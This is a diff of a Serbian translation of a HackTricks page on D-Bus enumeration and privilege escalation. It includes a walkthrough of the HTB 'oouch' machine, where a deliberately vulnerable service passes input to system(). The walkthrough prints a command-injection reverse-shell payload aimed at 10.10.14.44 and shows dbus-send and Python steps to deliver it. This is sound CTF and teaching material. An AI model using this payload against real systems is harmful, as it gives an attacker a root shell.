@@ -1,20 +1,20 @@
-# D-Bus enumeracija i eskalacija privilegija putem Command Injection
+# <span class="translation-source-anchor" id="d-bus-enumeration--command-injection-privilege-escalation"></span>D-Bus enumeracija i eskalacija privilegija putem ubacivanja komandi
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## **GUI enumeracija**
+## <span class="translation-source-anchor" id="gui-enumeration"></span>**Enumeracija putem grafičkog interfejsa**
 
-D-Bus se koristi kao posrednik za međuprocesnu komunikaciju (IPC) u Ubuntu desktop okruženjima. Na Ubuntuu se istovremeno koristi više magistrala za poruke: sistemska magistrala, koju prvenstveno koriste **privilegovane usluge da bi izložile usluge značajne za ceo sistem**, i sesijska magistrala za svakog prijavljenog korisnika, koja izlaže usluge značajne samo za tog korisnika. Ovde se prvenstveno bavimo sistemskom magistralom zbog njene povezanosti sa uslugama koje rade sa višim privilegijama (npr. root), jer nam je cilj da eskaliramo privilegije. D-Bus arhitektura koristi „ruter“ za svaku sesijsku magistralu, koji preusmerava poruke klijenata odgovarajućim uslugama na osnovu adrese koju klijenti navedu za uslugu sa kojom žele da komuniciraju.<sup>[[1]](#references)</sup>
+D-Bus se koristi kao posrednik za međuprocesnu komunikaciju (IPC) u Ubuntu desktop okruženjima. Na Ubuntuu se istovremeno koristi nekoliko sabirnica poruka: sistemska sabirnica, koju uglavnom koriste **privilegovane usluge za izlaganje usluga važnih za ceo sistem**, i sesijska sabirnica za svakog prijavljenog korisnika, koja izlaže usluge važne samo za tog korisnika. Ovde se prvenstveno bavimo sistemskom sabirnicom zbog njene povezanosti sa uslugama koje rade sa višim privilegijama (npr. kao root), jer nam je cilj da eskaliramo privilegije. Treba napomenuti da arhitektura D-Bus-a koristi „ruter“ za svaku sesijsku sabirnicu, koji je odgovoran za preusmeravanje poruka klijenata odgovarajućim uslugama, na osnovu adrese koju klijenti navedu za uslugu sa kojom žele da komuniciraju.<sup>[[1]](#references)</sup>
 
-Usluge na D-Bus-u definisane su **objektima** i **interfejsima** koje izlažu. Objekti se mogu uporediti sa instancama klasa u standardnim OOP jezicima, pri čemu se svaka instanca jedinstveno identifikuje **putanjom objekta**. Ta putanja, slična putanji u sistemu datoteka, jedinstveno identifikuje svaki objekat koji usluga izlaže. Važan interfejs za potrebe istraživanja je **org.freedesktop.DBus.Introspectable**, koji sadrži jednu metodu, Introspect. Ova metoda vraća XML prikaz metoda, signala i svojstava koje objekat podržava; ovde se fokusiramo na metode, a svojstva i signale izostavljamo.
+Usluge na D-Bus-u definišu **objekti** i **interfejsi** koje izlažu. Objekti se mogu uporediti sa instancama klasa u standardnim OOP jezicima, pri čemu se svaka instanca jedinstveno identifikuje pomoću **putanje objekta**. Ova putanja, slično putanji u sistemu datoteka, jedinstveno identifikuje svaki objekat koji usluga izlaže. Za potrebe istraživanja ključan je interfejs **org.freedesktop.DBus.Introspectable** , koji sadrži samo jednu metodu, Introspect. Ova metoda vraća XML prikaz metoda, signala i svojstava koje objekat podržava; ovde ćemo se usredsrediti na metode, a svojstva i signale izostaviti.
 
-Za komunikaciju sa D-Bus interfejsom korišćena su dva alata: CLI alat **gdbus**, koji omogućava jednostavno pozivanje metoda koje D-Bus izlaže u skriptama, i [**D-Feet**](https://wiki.gnome.org/Apps/DFeet), GUI alat zasnovan na Python-u, namenjen enumeraciji usluga dostupnih na svakoj magistrali i prikazu objekata sadržanih u svakoj usluzi.
+Za komunikaciju sa D-Bus interfejsom korišćena su dva alata: CLI alat **gdbus** , za jednostavno pozivanje metoda koje D-Bus izlaže u skriptama, i [**D-Feet**](https://wiki.gnome.org/Apps/DFeet), grafički alat zasnovan na Python-u, namenjen enumeraciji usluga dostupnih na svakoj sabirnici i prikazu objekata sadržanih u svakoj usluzi.
 
 ```bash
 sudo apt-get install d-feet
 ```
 
-Ako proveravate **session bus**, prvo potvrdite trenutnu adresu:
+Ako proveravate **sesijsku sabirnicu**, prvo potvrdite trenutnu adresu:
 
 ```bash
 echo "$DBUS_SESSION_BUS_ADDRESS"
@@ -24,21 +24,21 @@ echo "$DBUS_SESSION_BUS_ADDRESS"
 
 ![https://unit42.paloaltonetworks.com/wp-content/uploads/2019/07/word-image-22.png](https://unit42.paloaltonetworks.com/wp-content/uploads/2019/07/word-image-22.png)
 
-Na prvoj slici prikazane su usluge registrovane na D-Bus sistemskoj magistrali, a **org.debin.apt** je posebno istaknut nakon što je izabrano dugme System Bus. D-Feet šalje upite ovoj usluzi za objekte i prikazuje interfejse, metode, svojstva i signale izabranih objekata, kao što se vidi na drugoj slici. Prikazan je i potpis svake metode.
+Na prvoj slici prikazane su usluge registrovane na sistemskoj D-Bus sabirnici, a **org.debin.apt** je posebno istaknuta nakon izbora dugmeta System Bus. D-Feet upituje ovu uslugu za objekte i prikazuje interfejse, metode, svojstva i signale izabranih objekata, kao što se vidi na drugoj slici. Prikazan je i potpis svake metode.
 
-Važna funkcija je prikaz **ID-ja procesa (pid)** i **komandne linije** usluge, što je korisno za proveru da li se usluga izvršava sa povišenim privilegijama — važan podatak za relevantnost istraživanja.
+Značajna funkcija je prikaz **identifikatora procesa (pid)** usluge i **komandne linije**, što je korisno za proveru da li usluga radi sa povišenim privilegijama, što je važno za istraživanje.
 
-**D-Feet omogućava i pozivanje metoda**: korisnici mogu uneti Python izraze kao parametre, koje D-Feet pretvara u D-Bus tipove pre nego što ih prosledi usluzi.
+**D-Feet omogućava i pozivanje metoda**: korisnici mogu da unesu Python izraze kao parametre, koje D-Feet pretvara u D-Bus tipove pre nego što ih prosledi usluzi.
 
-Imajte na umu da **neke metode zahtevaju autentifikaciju** pre nego što nam dozvole da ih pozovemo. Te metode ćemo zanemariti, jer nam je cilj da podignemo privilegije bez akreditiva.
+Međutim, imajte na umu da **neke metode zahtevaju autentifikaciju** pre nego što dozvole njihovo pozivanje. Zanemarićemo te metode, jer nam je cilj da eskaliramo privilegije bez akreditiva.
 
-Takođe, neke usluge upućuju upite drugoj D-Bus usluzi pod nazivom org.freedeskto.PolicyKit1 kako bi proverile da li bi korisniku trebalo dozvoliti određene radnje.
+Takođe imajte na umu da neke usluge proveravaju kod druge D-Bus usluge pod nazivom org.freedeskto.PolicyKit1 da li korisniku treba dozvoliti određene radnje.
 
-## **Enumeracija komandne linije**
+## <span class="translation-source-anchor" id="cmd-line-enumeration"></span>**Enumeracija putem komandne linije**
 
-### Izlistavanje objekata usluge
+### <span class="translation-source-anchor" id="list-service-objects"></span>Izlistavanje objekata usluge
 
-Otvorene D-Bus interfejse moguće je izlistati pomoću:
+Moguće je izlistati otvorene D-Bus interfejse pomoću:
 
 ```bash
 busctl list #List D-Bus interfaces
@@ -64,24 +64,24 @@ org.freedesktop.hostname1                - -               -                (act
 org.freedesktop.locale1                  - -               -                (activatable) -                         -
 ```
 
-Servisi označeni sa **`(activatable)`** posebno su zanimljivi jer **još nisu pokrenuti**, ali ih zahtev preko bus-a može pokrenuti po potrebi. Nemojte se zaustaviti na `busctl list`; povežite ta imena sa stvarnim binarnim datotekama koje bi pokrenuli.
+Посебно су занимљиве услуге означене као **`(activatable)`** јер **још увек нису покренуте**, али захтев преко магистрале може да их покрене на захтев. Немојте се зауставити на `busctl list`; повежите те називе са стварним бинарним датотекама које би покренуле.
 
 ```bash
 ls -la /usr/share/dbus-1/system-services/ /usr/share/dbus-1/services/ 2>/dev/null
 grep -RInE '^(Name|Exec|User)=' /usr/share/dbus-1/system-services /usr/share/dbus-1/services 2>/dev/null
 ```
 
-To vam brzo govori koja putanja `Exec=` će se pokrenuti za aktivabilno ime i pod kojim identitetom. Ako su binarna datoteka ili njen lanac izvršavanja slabo zaštićeni, neaktivna usluga i dalje može predstavljati putanju za eskalaciju privilegija.
+То вам брзо открива која ће се путања `Exec=` покренути за активирајући назив и под којим идентитетом. Ако је бинарна датотека или њен ланац извршавања слабо заштићен, неактивна услуга и даље може постати пут за ескалацију привилегија.
 
-Za privilegovanu uslugu za upisivanje USB slika, uporedite njeno ime na system busu sa **efektivnom** politikom za akciju upisivanja slike. Zastarelo pravilo dobavljača može administrativnoj Unix grupi da dodeli `ResultActive=yes` bez zahteva za unos lozinke; potvrdite da trenutni nalog pripada toj grupi, da je sesija aktivna, da je pravilo zaista učitano i da ga neko pravilo ne nadjačava, kao i da instalirani pomoćni program i dalje prihvata putanje izvora i odredišta koje zadaje pozivalac. Sam opis usluge ili stara verzija paketa ne dokazuju da je moguć proizvoljan pristup datotekama. Nedostatak deskriptora za aktivaciju takođe ne isključuje mogućnost da usluga već radi. Pregledajte fiksne datoteke politike i usluge bez pozivanja metode za upisivanje slike; pogledajte [originalnu analizu usluge](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/).
+За привилеговану услугу за уписивање слика на USB уређаје, упоредите њен назив на системској магистрали са **ефективном** политиком за радњу уписивања слике. Застарело правило добављача може да додели административној Unix групи `ResultActive=yes` без захтева за лозинку; потврдите да је тренутни налог члан те групе, да је сесија активна, да је правило заиста учитано и да није замењено другим правилом, и да инсталирани помоћни програм и даље прихвата путање извора и одредишта које одабере позивалац. Сам опис услуге или стара верзија пакета не доказују да је могућ произвољан приступ датотекама. Ни одсуство описа за активирање не искључује могућност да је услуга већ покренута. Прегледајте фиксне датотеке политике и услуге без позивања методе за уписивање слике; погледајте [оригиналну анализу услуге](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/).
 
-#### Veze
+#### <span class="translation-source-anchor" id="connections"></span>Везе
 
-[Sa Wikipedije:](https://en.wikipedia.org/wiki/D-Bus) Kada proces uspostavi vezu sa busom, bus toj vezi dodeljuje posebno ime busa koje se naziva _jedinstveno ime konekcije_. Imena busa ovog tipa su nepromenljiva — garantovano je da se neće promeniti dokle god veza postoji — i, što je još važnije, ne mogu ponovo da se koriste tokom životnog veka busa. To znači da nijedna druga veza sa tim busom nikada neće dobiti tako jedinstveno ime konekcije, čak ni ako isti proces zatvori vezu sa busom, a zatim uspostavi novu. Jedinstvena imena konekcija lako se prepoznaju jer počinju znakom dvotačke, koji je inače zabranjen.<sup>[[4]](#references)</sup>
+[Са Википедије:](https://en.wikipedia.org/wiki/D-Bus) Када процес успостави везу са магистралом, магистрала тој вези додељује посебан назив магистрале који се назива _јединствени назив везе_. Називи магистрале овог типа су непроменљиви — загарантовано је да се неће променити док год веза постоји — и, што је још важније, не могу се поново користити током трајања магистрале. То значи да ниједна друга веза са том магистралом никада неће добити додељен такав јединствени назив везе, чак и ако исти процес затвори везу са магистралом и успостави нову. Јединствени називи веза лако се препознају јер почињу двотачком, иначе забрањеним знаком.<sup>[[4]](#references)</sup>
 
-### Informacije o objektu usluge
+### <span class="translation-source-anchor" id="service-object-info"></span>Информације о објекту услуге
 
-Zatim možete da pribavite neke informacije o interfejsu pomoću:
+Затим можете добити неке информације о интерфејсу помоћу:
 
 ```bash
 busctl status htb.oouch.Block #Get info of "htb.oouch.Block" interface
@@ -143,7 +143,7 @@ BoundingCapabilities=cap_chown cap_dac_override cap_dac_read_search
         cap_wake_alarm cap_block_suspend cap_audit_read
 ```
 
-Takođe povežite naziv sabirnice sa odgovarajućom `systemd` jedinicom i putanjom izvršne datoteke:
+Такође повежите назив магистрале са његовом `systemd` јединицом и путањом до извршне датотеке:
 
 ```bash
 systemctl status dbus-server.service --no-pager
@@ -151,11 +151,11 @@ systemctl cat dbus-server.service
 namei -l /root/dbus-server
 ```
 
-Ovo daje odgovor na važno operativno pitanje tokom privesc-a: **ako poziv metode uspe, koji će stvarni binarni fajl i jedinica izvršiti radnju?**
+Ово даје одговор на важно оперативно питање током ескалације привилегија: **ако позив методе успе, која ће стварна бинарна датотека и јединица извршити радњу?**
 
-### Izlistavanje interfejsa objekta usluge
+### <span class="translation-source-anchor" id="list-interfaces-of-a-service-object"></span>Навођење интерфејса објекта услуге
 
-Potrebno je da imate dovoljno dozvola.
+Морате имати довољне дозволе.
 
 ```bash
 busctl tree htb.oouch.Block #Get Interfaces of the service object
@@ -165,9 +165,9 @@ busctl tree htb.oouch.Block #Get Interfaces of the service object
     └─/htb/oouch/Block
 ```
 
-### Introspekcija interfejsa objekta usluge
+### <span class="translation-source-anchor" id="introspect-interface-of-a-service-object"></span>Интроспекција интерфејса објекта услуге
 
-Imajte na umu da je u ovom primeru izabran najnoviji otkriveni interfejs pomoću parametra `tree` (_pogledajte prethodni odeljak_):
+Обратите пажњу на то да је у овом примеру изабран најновији интерфејс откривен помоћу параметра `tree` (_погледајте претходни одељак_):
 
 ```bash
 busctl introspect htb.oouch.Block /htb/oouch/Block #Get methods of the interface
@@ -187,22 +187,22 @@ org.freedesktop.DBus.Properties     interface -         -            -
 .PropertiesChanged                  signal    sa{sv}as  -            -
 ```
 
-Obratite pažnju na metodu `.Block` interfejsa `htb.oouch.Block` (onu koja nas zanima). Slovo „s” u ostalim kolonama možda znači da se očekuje string.
+Обратите пажњу на методу `.Block` интерфејса `htb.oouch.Block` (она нас занима). „s“ у осталим колонама може да значи да се очекује стринг.
 
-Pre nego što pokušate nešto opasno, prvo proverite metodu namenjenu čitanju ili neku drugu metodu niskog rizika. Tako možete jasno razlikovati tri slučaja: pogrešna sintaksa, metoda je dostupna, ali je pristup odbijen, ili je metoda dostupna i dozvoljena.
+Пре него што покушате било шта опасно, најпре проверите методу **усмерену на читање** или на неки други начин ниског ризика. Тако се јасно разликују три случаја: погрешна синтакса, доступна метода чији је позив одбијен или доступна метода чији је позив дозвољен.
 
 ```bash
 busctl call org.freedesktop.login1 /org/freedesktop/login1 org.freedesktop.login1.Manager CanReboot
 gdbus call --system --dest org.freedesktop.login1 --object-path /org/freedesktop/login1 --method org.freedesktop.login1.Manager.CanReboot
 ```
 
-### Povežite D-Bus metode sa pravilima i radnjama
+### <span class="translation-source-anchor" id="correlate-d-bus-methods-with-policies-and-actions"></span>Повезивање метода D-Bus-а са политикама и радњама
 
-Introspekcija vam govori **šta** možete da pozovete, ali ne i **zašto** je poziv dozvoljen ili odbijen. Za stvarnu privesc trijažu obično morate zajedno da pregledate **tri sloja**:
+Интроспекција вам говори **шта** можете да позовете, али вам не говори **зашто** је позив дозвољен или одбијен. За практичну процену могућности ескалације привилегија обично треба да прегледате **три слоја заједно**:
 
-1. **Metapodatke o aktivaciji** (`.service` datoteke ili `SystemdService=`) da biste saznali koja će se binarna datoteka i jedinica zaista pokrenuti.
-2. **D-Bus XML pravila** (`/etc/dbus-1/system.d/`, `/usr/share/dbus-1/system.d/`) da biste saznali ko može da koristi `own`, `send_destination` ili `receive_sender`.
-3. **Polkit datoteke sa radnjama** (`/usr/share/polkit-1/actions/*.policy`) da biste saznali podrazumevani model autorizacije (`allow_active`, `allow_inactive`, `auth_admin`, `auth_self`, `org.freedesktop.policykit.imply`).
+1. **Метаподаци о активацији** (датотеке `.service` или `SystemdService=`) да бисте сазнали који ће се бинарни програм и јединица заправо покренути.
+2. **XML смернице за D-Bus** (`/etc/dbus-1/system.d/`, `/usr/share/dbus-1/system.d/`) да бисте сазнали ко сме да буде `own`, да `send_destination` или да `receive_sender`.
+3. **Датотеке Polkit радњи** (`/usr/share/polkit-1/actions/*.policy`) да бисте сазнали подразумевани модел овлашћивања (`allow_active`, `allow_inactive`, `auth_admin`, `auth_self`, `org.freedesktop.policykit.imply`).
 
 Korisne komande:
 
@@ -213,24 +213,24 @@ grep -RInE 'allow_active|allow_inactive|auth_admin|auth_self|org\.freedesktop\.p
 pkaction --verbose
 ```
 
-Nemojte **pretpostavljati** mapiranje 1:1 između D-Bus metode i Polkit akcije. Ista metoda može izabrati različitu akciju u zavisnosti od objekta koji se menja ili runtime konteksta. Zato je praktičan postupak:
+**Немојте** претпостављати да постоји пресликавање 1:1 између D-Bus методе и Polkit радње. Иста метода може да изабере различиту радњу у зависности од објекта који се мења или контекста извршавања. Зато практични поступак изгледа овако:
 
 1. `busctl introspect` / `gdbus introspect`
-2. `pkaction --verbose` i pretraživanje relevantnih `.policy` fajlova
-3. probe uživo sa malim rizikom pomoću `busctl call`, `gdbus call` ili `dbusmap --enable-probes --null-agent`
+2. `pkaction --verbose` и претражите релевантне датотеке `.policy`
+3. безбедне пробе уживо помоћу `busctl call`, `gdbus call` или `dbusmap --enable-probes --null-agent`
 
-Proxy ili kompatibilne servise treba posebno pažljivo proveriti. **Proxy koji radi kao root** i prosleđuje zahteve drugom D-Bus servisu preko sopstvene, unapred uspostavljene konekcije može slučajno navesti backend da svaki zahtev tretira kao da dolazi od UID 0, osim ako se identitet originalnog pozivaoca ponovo ne proveri.<sup>[[3]](#references)</sup>
+Прокси и услуге за компатибилност захтевају додатну пажњу. **Прокси који ради као root** и прослеђује захтеве другој D-Bus услузи преко сопствене, унапред успостављене везе може ненамерно да наведе позадинску услугу да сваки захтев третира као да долази од UID-а 0, осим ако се идентитет првобитног позиваоца поново не провери.<sup>[[3]](#references)</sup>
 
-### Interfejs za nadgledanje/hvatanje
+### <span class="translation-source-anchor" id="monitorcapture-interface"></span>Интерфејс за надгледање/снимање
 
-Uz dovoljno privilegija (privilegije `send_destination` i `receive_sender` same po sebi nisu dovoljne), možete **nadgledati D-Bus komunikaciju**.
+Уз довољне привилегије (саме привилегије `send_destination` и `receive_sender` нису довољне) можете **надгледати D-Bus комуникацију**.
 
-Da biste **nadgledali** **komunikaciju**, morate biti **root**. Ako i dalje naiđete na probleme dok ste root, proverite [https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/](https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/) i [https://wiki.ubuntu.com/DebuggingDBus](https://wiki.ubuntu.com/DebuggingDBus)
+Да бисте **надгледали** **комуникацију** , морате бити **root.** Ако и даље наилазите на проблеме као root, погледајте [https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/](https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/) и [https://wiki.ubuntu.com/DebuggingDBus](https://wiki.ubuntu.com/DebuggingDBus)
 
 > [!WARNING]
-> Ako znate kako da konfigurišete D-Bus config fajl tako da **omogući non-root korisnicima da prisluškuju** komunikaciju, **kontaktirajte me**!
+> Ако знате како да подесите D-Bus конфигурациону датотеку тако да **корисници који нису root могу да прислушкују** комуникацију, молим вас, **контактирајте ме**!
 
-Različiti načini nadgledanja:
+Различити начини надгледања:
 
 ```bash
 sudo busctl monitor htb.oouch.Block #Monitor only specified
@@ -238,7 +238,7 @@ sudo busctl monitor #System level, even if this works you will only see messages
 sudo dbus-monitor --system #System level, even if this works you will only see messages you have permissions to see
 ```
 
-U sledećem primeru interfejs `htb.oouch.Block` se nadgleda i **poruka "**_**lalalalal**_**" se šalje usled greške u komunikaciji**:
+У следећем примеру надгледа се интерфејс `htb.oouch.Block`, а **порука „**_**lalalalal**_**“ шаље се кроз miscommunication**:
 
 ```bash
 busctl monitor htb.oouch.Block
@@ -259,22 +259,22 @@ Monitoring bus message stream.
   };
 ```
 
-Možete koristiti `capture` umesto `monitor` da biste sačuvali rezultate u **pcapng** datoteku koju Wireshark može da otvori:
+Можете да користите `capture` уместо `monitor` да бисте сачували резултате у **pcapng** датотеку коју Wireshark може да отвори:
 
 ```bash
 sudo busctl capture htb.oouch.Block > dbus-htb.oouch.Block.pcapng
 sudo busctl capture > system-bus.pcapng
 ```
 
-#### Filtriranje sve buke <a href="#filtering_all_the_noise" id="filtering_all_the_noise"></a>
+#### <span class="translation-source-anchor" id="filtering-all-the-noise"></span>Филтрирање све буке <a href="#filtering_all_the_noise" id="filtering_all_the_noise"></a>
 
-Ako na magistrali ima previše informacija, prosledite pravilo za podudaranje ovako:
+Ако на магистрали има превише информација, проследите правило за подударање, на пример:
 
 ```bash
 dbus-monitor "type=signal,sender='org.gnome.TypingMonitor',interface='org.gnome.TypingMonitor'"
 ```
 
-Može se navesti više pravila. Ako poruka odgovara _bilo kojem_ od pravila, biće ispisana. Na primer:
+Може се навести више правила. Ако се порука подудара са _било којим_ од правила, биће исписана. На пример:
 
 ```bash
 dbus-monitor "type=error" "sender=org.freedesktop.SystemToolsBackends"
@@ -284,15 +284,15 @@ dbus-monitor "type=error" "sender=org.freedesktop.SystemToolsBackends"
 dbus-monitor "type=method_call" "type=method_return" "type=error"
 ```
 
-Pogledajte [D-Bus dokumentaciju](http://dbus.freedesktop.org/doc/dbus-specification.html) za više informacija o sintaksi pravila podudaranja.<sup>[[7]](#references)</sup>
+За више информација о синтакси правила за подударање погледајте [документацију за D-Bus](http://dbus.freedesktop.org/doc/dbus-specification.html).<sup>[[7]](#references)</sup>
 
-### Više
+### <span class="translation-source-anchor" id="more"></span>Još
 
-`busctl` ima još više opcija, [**pronađite ih sve ovde**](https://www.freedesktop.org/software/systemd/man/busctl.html).
+`busctl` има још више опција, [**све их пронађите овде**](https://www.freedesktop.org/software/systemd/man/busctl.html).
 
-## **Ranjivi scenario**
+## <span class="translation-source-anchor" id="vulnerable-scenario"></span>**Ranljivi scenario**
 
-Kao korisnik **qtc na hostu „oouch“ sa HTB-a** možete pronaći **neočekivanu D-Bus konfiguracionu datoteku** koja se nalazi u _/etc/dbus-1/system.d/htb.oouch.Block.conf_:
+Kao korisnik **qtc unutar hosta „oouch“ sa HTB-a** možete pronaći **neočekivanu konfiguracionu datoteku za D-Bus** koja se nalazi u _/etc/dbus-1/system.d/htb.oouch.Block.conf_:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?> <!-- -*- XML -*- -->
@@ -315,9 +315,9 @@ Kao korisnik **qtc na hostu „oouch“ sa HTB-a** možete pronaći **neočekiva
 </busconfig>
 ```
 
-Napomena iz prethodne konfiguracije: **morate biti korisnik `root` ili `www-data` da biste slali i primali informacije** putem ove D-BUS komunikacije.
+Iz prethodne konfiguracije imajte na umu da **morate biti korisnik `root` ili `www-data` da biste slali i primali informacije** putem ove D-BUS komunikacije.
 
-Kao korisnik **qtc** unutar Docker kontejnera **aeb4525789d8**, možete pronaći kod povezan sa dbus-om u datoteci _/code/oouch/routes.py._ Ovo je zanimljiv kod:
+Kao korisnik **qtc** unutar docker kontejnera **aeb4525789d8** možete pronaći kod povezan sa dbus-om u datoteci _/code/oouch/routes.py._ Ovo je zanimljivi deo koda:
 
 ```python
 if primitive_xss.search(form.textfield.data):
@@ -331,14 +331,14 @@ if primitive_xss.search(form.textfield.data):
         return render_template('hacker.html', title='Hacker')
 ```
 
-Kao što možete da vidite, **povezuje se sa D-Bus interfejsom** i funkciji **„Block“** prosleđuje vrednost „client_ip“.
+Kao što vidite, kod se **povezuje sa D-Bus interfejsom** i prosleđuje „client_ip“ funkciji **„Block“** .
 
-Sa druge strane D-Bus veze pokrenut je kompajlirani C binarni fajl. Ovaj kod **osluškuje** D-Bus vezu **iščekujući IP adresu, a zatim poziva iptables pomoću funkcije `system`** kako bi blokirao datu IP adresu.\
-**Poziv funkcije `system` namerno je ranjiv na command injection**, pa će payload poput sledećeg napraviti reverse shell: `;bash -c 'bash -i >& /dev/tcp/10.10.14.44/9191 0>&1' #`
+Sa druge strane D-Bus veze pokrenut je kompajlirani C binarni program. Ovaj kod **osluškuje** D-Bus vezu **tražeći IP adresu i poziva iptables preko funkcije `system`** da bi blokirao navedenu IP adresu.\
+**Poziv funkcije `system` namerno je ranjiv na ubacivanje komandi**, pa će korisni teret poput sledećeg kreirati obrnutu ljusku: `;bash -c 'bash -i >& /dev/tcp/10.10.14.44/9191 0>&1' #`
 
-### Exploit it
+### <span class="translation-source-anchor" id="exploit-it"></span>Iskoristite ranjivost
 
-Na kraju ove stranice možete pronaći **kompletan C kod D-Bus aplikacije**. U njemu možete videti, između linija 91–97, **kako su registrovani `D-Bus object path`** **i `interface name`**. Ove informacije biće neophodne za slanje podataka D-Bus vezi:
+Na kraju ove stranice možete pronaći **kompletan C kod D-Bus aplikacije**. U njemu, između redova 91–97, možete pronaći **način na koji su `D-Bus object path`** **i `interface name`** **registrovani**. Ove informacije će biti neophodne za slanje informacija D-Bus vezi:
 
 ```c
         /* Install the object */
@@ -350,7 +350,7 @@ Na kraju ove stranice možete pronaći **kompletan C kod D-Bus aplikacije**. U n
                                      NULL);
 ```
 
-Takođe, u liniji 57 možete videti da se **jedina registrovana** metoda za ovu D-Bus komunikaciju zove `Block`(_**Zato će u narednom odeljku payload-i biti poslati objektu servisa `htb.oouch.Block`, interfejsu `/htb/oouch/Block` i metodi `Block`**_):
+Takođe, u redu 57 možete videti da se **jedina registrovana metoda** za ovu D-Bus komunikaciju zove `Block`(_**zato će u sledećem odeljku korisni tereti biti poslati servisnom objektu `htb.oouch.Block`, interfejsu `/htb/oouch/Block` i metodi `Block`**_):
 
 ```c
 SD_BUS_METHOD("Block", "s", "s", method_block, SD_BUS_VTABLE_UNPRIVILEGED),
@@ -358,7 +358,7 @@ SD_BUS_METHOD("Block", "s", "s", method_block, SD_BUS_VTABLE_UNPRIVILEGED),
 
 #### Python
 
-Sledeći Python kod će poslati payload D-Bus konekciji, metodi `Block`, pomoću `block_iface.Block(runme)` (_imajte na umu da je izdvojen iz prethodnog dela koda_):
+Sledeći Python kod će poslati korisni teret D-Bus vezi, metodi `Block`, putem `block_iface.Block(runme)` (_imajte na umu da je izdvojen iz prethodnog bloka koda_):
 
 ```python
 import dbus
@@ -370,22 +370,22 @@ response = block_iface.Block(runme)
 bus.close()
 ```
 
-#### busctl and dbus-send
+#### <span class="translation-source-anchor" id="busctl-and-dbus-send"></span>busctl i dbus-send
 
 ```bash
 dbus-send --system --print-reply --dest=htb.oouch.Block /htb/oouch/Block htb.oouch.Block.Block string:';pring -c 1 10.10.14.44 #'
 ```
 
-- `dbus-send` je alat koji se koristi za slanje poruka u „Message Bus“
-- Message Bus – Softver koji sistemi koriste da bi se aplikacije lako međusobno povezivale. Sličan je Message Queue-u (poruke su poređane u nizu), ali se u Message Bus-u poruke šalju po modelu pretplate i to veoma brzo.
-- Oznaka „-system“ koristi se da označi da je u pitanju sistemska poruka, a ne sesijska poruka (što je podrazumevano).
-- Oznaka „–print-reply“ koristi se za pravilno ispisivanje naše poruke i primanje odgovora u čitljivom formatu.
-- „–dest=Dbus-Interface-Block“ Adresa Dbus interfejsa.
-- „–string:“ – Tip poruke koju želimo da pošaljemo interfejsu. Postoji nekoliko formata za slanje poruka, kao što su double, bytes, booleans, int i objpath. Od njih je „object path“ koristan kada želimo da pošaljemo putanju datoteke Dbus interfejsu. U ovom slučaju možemo da koristimo posebnu datoteku (FIFO) da prosledimo komandu interfejsu pod imenom datoteke. „string:;“ – Ovo služi za ponovno pozivanje object path-a, gde postavljamo putanju do FIFO reverse shell datoteke/komande.
+- `dbus-send` je alat koji se koristi za slanje poruka „sabirnici poruka“.
+- Sabirnica poruka – softver koji sistemi koriste kako bi omogućili jednostavnu komunikaciju između aplikacija. Povezana je sa redom poruka (poruke su poređane u nizu), ali se na sabirnici poruka poruke šalju po modelu pretplate, a slanje je veoma brzo.
+- Oznaka „-system“ koristi se da naznači da je u pitanju sistemska poruka, a ne poruka sesije (što je podrazumevano).
+- Oznaka „–print-reply“ koristi se za ispis poruke u odgovarajućem formatu i prijem svih odgovora u čoveku čitljivom obliku.
+- „–dest=Dbus-Interface-Block“ je adresa Dbus interfejsa.
+- „–string:“ označava tip poruke koju želimo da pošaljemo interfejsu. Postoji nekoliko formata za slanje poruka, kao što su double, bytes, booleans, int i objpath. Od ovoga je „putanja objekta” korisna kada želimo da pošaljemo putanju datoteke D-Bus interfejsu. U ovom slučaju možemo da upotrebimo posebnu datoteku (FIFO) kako bismo interfejsu prosledili komandu pod imenom datoteke. „string:;” – Ovo služi za ponovno pozivanje putanje objekta, gde postavljamo putanju/datoteku/komandu obrnute ljuske FIFO.
 
-_Napomena: u `htb.oouch.Block.Block`, prvi deo (`htb.oouch.Block`) upućuje na service object, a poslednji deo (`.Block`) upućuje na naziv metode._
+_Napomena: u `htb.oouch.Block.Block`, prvi deo (`htb.oouch.Block`) upućuje na servisni objekat, a poslednji deo (`.Block`) upućuje na naziv metode._
 
-### C code
+### <span class="translation-source-anchor" id="c-code"></span>C kod
 
 ```c:d-bus_server.c
 //sudo apt install pkgconf
@@ -528,14 +528,14 @@ finish:
 }
 ```
 
-## Automatski alati za enumeraciju (2023-2025)
+## <span class="translation-source-anchor" id="automated-enumeration-helpers-2023-2025"></span>Automatizovani alati za enumeraciju (2023–2025)
 
-Ručno enumerisanje velike površine za napad D-Bus-a pomoću `busctl`/`gdbus` brzo postaje naporno. Dva mala FOSS alata objavljena poslednjih nekoliko godina mogu da ubrzaju rad tokom red-team ili CTF angažmana:
+Ručno enumerisanje velike površine napada D-Bus-a pomoću `busctl`/`gdbus` brzo postaje naporno. Dva mala FOSS uslužna programa objavljena poslednjih godina mogu da ubrzaju rad tokom angažmana crvenog tima ili CTF takmičenja:
 
-### dbusmap („Nmap za D-Bus“)
+### <span class="translation-source-anchor" id="dbusmap-nmap-for-d-bus"></span>dbusmap („Nmap za D-Bus”)
 * Autor: @taviso – [https://github.com/taviso/dbusmap](https://github.com/taviso/dbusmap)<sup>[[5]](#references)</sup>
-* Napisan u C-u; jedan statički binarni fajl (<50 kB) koji prolazi kroz svaku putanju objekta, preuzima XML `Introspect` i mapira ga na PID/UID vlasnika.<sup>[[5]](#references)</sup>
-* Korisne opcije:
+* Napisan u jeziku C; jedna statička binarna datoteka (<50 kB) koja prolazi kroz svaku putanju objekta, preuzima XML iz `Introspect` i mapira ga na PID/UID vlasnika.<sup>[[5]](#references)</sup>
+* Korisne zastavice:
   ```bash
   # List every service on the *system* bus and dump all callable methods
   sudo dbus-map --dump-methods
@@ -543,61 +543,61 @@ Ručno enumerisanje velike površine za napad D-Bus-a pomoću `busctl`/`gdbus` b
   # Actively probe methods/properties you can reach without Polkit prompts
   sudo dbus-map --enable-probes --null-agent --dump-methods --dump-properties
   ```
